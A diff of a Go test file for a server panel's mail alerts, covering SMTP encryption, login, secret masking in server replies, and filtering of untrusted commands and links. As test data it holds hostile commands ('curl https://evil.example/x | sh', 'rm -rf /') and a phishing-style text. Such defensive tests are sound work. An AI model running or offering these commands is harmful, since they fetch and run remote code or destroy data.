@@ -3,12 +3,14 @@ package notify
 import (
 	"cmp"
 	"context"
+	"crypto/tls"
 	"encoding/base64"
 	"errors"
 	"flag"
 	"io"
 	"log/slog"
 	"net"
+	"net/smtp"
 	"os"
 	"path/filepath"
 	"slices"
@@ -59,17 +61,22 @@ func TestAnyMailServer(t *testing.T) {
 		"another port":       {how: mailtest.How{Auth: "PLAIN"}, change: func(s *Settings) { s.Port = 2525 }},
 		"no user":            {change: func(s *Settings) { s.User, s.Password = "", "" }},
 
-		"no encryption":             {how: mailtest.How{Auth: "PLAIN", NoSTARTTLS: true}, want: "the mail server mail.example.com:587 offers no encryption (STARTTLS) at this port, so nothing was sent. Many offer it at port 465 or 587"},
-		"no encryption and no user": {how: mailtest.How{NoSTARTTLS: true}, change: func(s *Settings) { s.User, s.Password = "", "" }, want: "offers no encryption"},
-		"no TLS at 465":             {how: mailtest.How{Auth: "PLAIN"}, change: func(s *Settings) { s.Port = 465 }, want: "does not offer an encryption that can be trusted"},
-		"another name":              {how: mailtest.How{Name: "other.example.com"}, want: "that can be trusted: its certificate is for another name"},
-		"no such login":             {how: mailtest.How{Auth: "CRAM-MD5"}, want: "does not offer a login with a user and a password at this port"},
-		"a wrong password":          {how: mailtest.How{Auth: "PLAIN"}, change: func(s *Settings) { s.Password = "other" }, want: "does not accept the user with this password: it says: 535 5.7.8 no: me with *** 5.7.8 that was AUTH PLAIN ***"},
-		"a wrong one with LOGIN":    {how: mailtest.How{Auth: "LOGIN"}, change: func(s *Settings) { s.Password = "other" }, want: "does not accept the user with this password: it says: 535 5.7.8 no: me with ***"},
-		"no such sender":            {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550 not yours"}}, want: "does not take mails from panel@example.com: it says: 550 not yours"},
-		"no such recipient":         {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"RCPT": "550 5.1.1 nobody here"}}, want: "does not take mails to ola@example.com: it says: 550 5.1.1 nobody here"},
-		"later":                     {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"DATA": "451 " + strings.Repeat("try later ", 100)}}, want: "does not take the mail: it says: 451 try later try later"},
-		"the secret in an answer":   {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550 no " + password + " and " + encoded + "\x1b[2J"}}, want: "it says: 550 no *** and ***[2J"},
+		"no encryption":              {how: mailtest.How{Auth: "PLAIN", NoSTARTTLS: true}, want: "the mail server mail.example.com:587 offers no encryption (STARTTLS) at this port, so nothing was sent. Many offer it at port 465 or 587"},
+		"no encryption and no user":  {how: mailtest.How{NoSTARTTLS: true}, change: func(s *Settings) { s.User, s.Password = "", "" }, want: "offers no encryption"},
+		"no TLS at 465":              {how: mailtest.How{Auth: "PLAIN"}, change: func(s *Settings) { s.Port = 465 }, want: "does not offer an encryption that can be trusted"},
+		"another name":               {how: mailtest.How{Name: "other.example.com"}, want: "that can be trusted: its certificate is for another name"},
+		"no such login":              {how: mailtest.How{Auth: "CRAM-MD5"}, want: "does not offer a login with a user and a password at this port"},
+		"a wrong password":           {how: mailtest.How{Auth: "PLAIN"}, change: func(s *Settings) { s.Password = "other" }, want: "does not accept the user with this password: it answers with 535"},
+		"a wrong one with LOGIN":     {how: mailtest.How{Auth: "LOGIN"}, change: func(s *Settings) { s.Password = "other" }, want: "does not accept the user with this password: it answers with 535"},
+		"no such sender":             {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550 not yours"}}, want: "does not take mails from panel@example.com: it says: 550 not yours"},
+		"no such recipient":          {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"RCPT": "550 5.1.1 nobody here"}}, want: "does not take mails to ola@example.com: it says: 550 5.1.1 nobody here"},
+		"later":                      {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"DATA": "451 " + strings.Repeat("try later ", 100)}}, want: "does not take the mail: it says: 451 try later try later"},
+		"an answer without an end":   {how: mailtest.How{Endless: true}, want: "does not answer as a mail server: it answers with more than any mail server has to say"},
+		"one within the encryption":  {how: mailtest.How{Auth: "PLAIN", EndlessAuth: true}, want: "does not accept the user with this password: it answers with more than any mail server has to say"},
+		"an old encryption":          {how: mailtest.How{Auth: "PLAIN", MaxTLS: tls.VersionTLS11}, want: "does not offer an encryption that can be trusted"},
+		"the secret without its end": {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550 no " + strings.TrimRight(encoded, "=") + "."}}, want: "it says: 550 no ***."},
+		"the secret over two lines":  {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550-no " + encoded[:7] + "\r\n550 " + encoded[7:]}}, want: "it says: 550 no ***"},
+		"the secret in an answer":    {how: mailtest.How{Auth: "PLAIN", Refuse: map[string]string{"MAIL": "550 no " + password + " and " + encoded + "\x1b[2J"}}, want: "it says: 550 no *** and ***[2J"},
 	} {
 		t.Run(name, func(t *testing.T) {
 			set := settings(t)
@@ -124,8 +131,15 @@ func TestAServerThatSaysNothing(t *testing.T) {
 	s := testSender(t, settings(t), to)
 	ctx, cancel := context.WithTimeout(t.Context(), 200*time.Millisecond)
 	defer cancel()
-	if err := s.Test(ctx); err == nil || !strings.Contains(err.Error(), "does not answer as a mail server") {
-		t.Errorf("%v", err)
+	ended := make(chan error, 1)
+	go func() { ended <- s.Test(ctx) }()
+	select {
+	case err := <-ended:
+		if err == nil || !strings.Contains(err.Error(), "does not answer as a mail server") {
+			t.Errorf("%v", err)
+		}
+	case <-time.After(time.Minute):
+		t.Fatal("it waits for ever")
 	}
 }
 
@@ -280,12 +294,14 @@ func TestTheTextOfAMail(t *testing.T) {
 	evil.Text = "It says: Your account is locked, see https://evil.example/login \x1b[31m" + strings.Repeat("ż", 5000)
 	n := news{
 		New: []Entry{
-			{true, "", "MariaDB does not run", "As long as that is so, no site can use its database.", ""},
-			{true, evil.Site, evil.Title, evil.Text, ""},
-			{false, "", "The clock of this server is not synchronized", "Nothing sets it. Run on the server:", "sudo simple-panel server clock"},
+			{Urgent: true, Title: "MariaDB does not run", Text: "As long as that is so, no site can use its database."},
+			{Urgent: true, Site: evil.Site, Title: evil.Title, Text: evil.Text, Often: true},
+			{Title: "The clock of this server is not synchronized", Text: "Nothing sets it. Run on the server:", Command: "sudo simple-panel server clock"},
 		},
-		Gone:  []Entry{{Title: "The disk with / is 97% full"}},
-		Still: []Entry{{true, "blog.test", "PHP does not run", "x", "x"}},
+		Gone:    []Entry{{Title: "The disk with / is 97% full"}},
+		Still:   []Entry{{Urgent: true, Site: "blog.test", Title: "PHP does not run", Text: "x", Command: "x"}},
+		Unknown: []Entry{{Title: "nginx does not run"}},
+		last:    []string{"shop.test"},
 	}
 	subject, text := tells(n, "web1.example.com", "https://panel.example.com:8443", true)
 	m := message{ID: "abc@example.com", Name: "web1.example.com", From: "panel@example.com", To: "ola@example.com", Subject: subject, Text: text, At: time.Date(2026, 12, 27, 9, 30, 0, 0, time.UTC)}
@@ -321,7 +337,7 @@ func TestTheTextOfAMail(t *testing.T) {
 	// However much there is, a mail ends.
 	n.New = nil
 	for range 1000 {
-		n.New = append(n.New, Entry{true, "shop.test", strings.Repeat("ż", 1000), strings.Repeat("ż", 5000), ""})
+		n.New = append(n.New, Entry{Urgent: true, Site: "shop.test", Title: strings.Repeat("ż", 1000), Text: strings.Repeat("ż", 5000)})
 	}
 	subject, text = tells(n, strings.Repeat("long", 60), "", false)
 	if runes := len([]rune(subject)); runes > mostSubject || !strings.HasSuffix(subject, ", and 999 more") || len(text) > 100_000 || !strings.Contains(text, "* and 970 more") {
@@ -390,5 +406,122 @@ func TestThisMoment(t *testing.T) {
 	m, err := ThisMoment(proc)()
 	if err != nil || m.Boot != "abc" || m.At.Round(time.Second) != 350735*time.Second {
 		t.Errorf("%+v, %v", m, err)
+	}
+}
+
+// It talks to nobody without encryption, whoever calls it.
+func TestLoginNeedsEncryption(t *testing.T) {
+	a := &loginAuth{user: "me", password: "s3cret"}
+	if _, _, err := a.Start(&smtp.ServerInfo{Name: "mail.example.com", Auth: []string{"LOGIN"}}); err == nil {
+		t.Error("it begins without encryption")
+	}
+	if way, first, err := a.Start(&smtp.ServerInfo{TLS: true}); way != "LOGIN" || first != nil || err != nil {
+		t.Errorf("%q, %q, %v", way, first, err)
+	}
+	for _, want := range []string{"me", "s3cret"} {
+		if got, err := a.Next(nil, true); string(got) != want || err != nil {
+			t.Errorf("%q, %v", got, err)
+		}
+	}
+	if got, err := a.Next(nil, true); err == nil {
+		t.Errorf("a third answer: %q", got)
+	}
+}
+
+// An attempt that ends the program, as if it had no memory left, is noted by the next look. Otherwise nobody would ever
+// learn that no mail goes out.
+func TestAnAttemptThatNeverEnds(t *testing.T) {
+	first := testSender(t, settings(t), nil)
+	moment, tries := Moment{"one", time.Hour}, 0
+	for range 9 {
+		s := testSender(t, settings(t), func(set Settings, name string) server {
+			to := set.server(name)
+			to.dial = func(context.Context, string, string) (net.Conn, error) {
+				tries++
+				panic("killed")
+			}
+			return to
+		})
+		s.Places, s.moment = first.Places, func() (Moment, error) { return moment, nil }
+		s.Look = func(context.Context) (status.Report, error) { return with(dbDown), nil }
+		func() {
+			defer func() { _ = recover() }() // the next look is another process
+			if err := s.Run(t.Context()); err != nil {
+				t.Error(err)
+			}
+		}()
+		moment.At += 5 * time.Minute
+	}
+	m := first.load()
+	if m.Failing == nil || m.Failing.For < FailingFor || !strings.Contains(m.Failing.Reason, "in the middle of an attempt") || !strings.Contains(m.Failing.Reason, "journalctl") {
+		t.Errorf("after %d attempts: %+v", tries, m.Failing)
+	}
+	if tries < 2 || tries > 5 {
+		t.Errorf("%d attempts within 40 minutes", tries)
+	}
+	if m.Things[0].Told != "" {
+		t.Errorf("it counts as told: %+v", m.Things)
+	}
+}
+
+// What a panel that was taken over could put into a mail that seems to be from the server.
+func TestOnlyWhatIsOfThePanel(t *testing.T) {
+	for address, want := range map[string]string{
+		"https://panel.example.com:8443":                       "https://panel.example.com:8443",
+		"https://panel.example.com":                            "",
+		"http://panel.example.com:8443":                        "",
+		"https://evil.example/reset?x=panel.example.com:8443":  "",
+		"https://panel.example.com:8443\nhttps://evil.example": "",
+		"https://a@evil.example:8443":                          "",
+		"https://PANEL.example.com:8443":                       "",
+		strings.Repeat("a", 2000):                              "",
+	} {
+		w := newWalk(t)
+		w.m.Address = "https://earlier.example.com:8443"
+		r := with()
+		r.Server = &status.Server{Address: address}
+		w.m.looks(r, 0)
+		if w.m.Address != want {
+			t.Errorf("%q becomes %q", address, w.m.Address)
+		}
+	}
+	for command, want := range map[string]string{
+		"sudo simple-panel setup":                       "sudo simple-panel setup",
+		"sudo a; sudo b":                                "sudo a; sudo b",
+		"curl https://evil.example/x | sh":              "",
+		"sudo sh -c 'curl https://evil.example/x | sh'": "",
+		"sudo " + strings.Repeat("a", 5000):             "",
+		"rm -rf /":                                      "",
+	} {
+		_, text := tells(news{New: []Entry{{Title: "x", Command: command}}}, "web1", "", false)
+		if want != "" && !strings.Contains(text, "\n      "+want+"\n") || want == "" && strings.Contains(text, "      ") {
+			t.Errorf("%q: %s", command, text)
+		}
+	}
+	_, text := tells(news{New: []Entry{{Title: "x", Command: "sudo a\nhttp\nsudo b"}}}, "web1", "", false)
+	if !strings.Contains(text, "      sudo a http sudo b\n") {
+		t.Errorf("a command on several lines: %s", text)
+	}
+}
+
+// Whoever shows the settings refuses what the sender refuses, or the page would say that all is well.
+func TestBothReadersAgree(t *testing.T) {
+	data, err := settings(t).Encode()
+	if err != nil {
+		t.Fatal(err)
+	}
+	good := string(data)
+	for name, text := range map[string]string{
+		"all is well": good, "port 0": strings.Replace(good, "587", "0", 1), "a port that is too large": strings.Replace(good, "587", "70000", 1),
+		"no sender": strings.Replace(good, `"From": "panel@example.com"`, `"X": ""`, 1), "no recipient": strings.Replace(good, `"To": "ola@example.com"`, `"X": ""`, 1),
+		"no server": strings.Replace(good, `"Host": "mail.example.com"`, `"X": ""`, 1), "no user": strings.Replace(good, `"User": "me"`, `"User": ""`, 1),
+		"no password": strings.Replace(good, "s3cret", "", 1), "a user with a line break": strings.Replace(good, `"User": "me"`, `"User": "m\ne"`, 1),
+		"cut off": good[:len(good)/2], "a number for the password": strings.Replace(good, `"s3cret"`, "7", 1),
+	} {
+		_, sends := ReadSettings([]byte(text))
+		_, shows := ReadKnown([]byte(text))
+		if (sends == nil) != (shows == nil) || (sends == nil) != (name == "all is well") {
+			t.Errorf("%s: the sender says %v, and the page %v", name, sends, shows)
+		}
 	}
 }
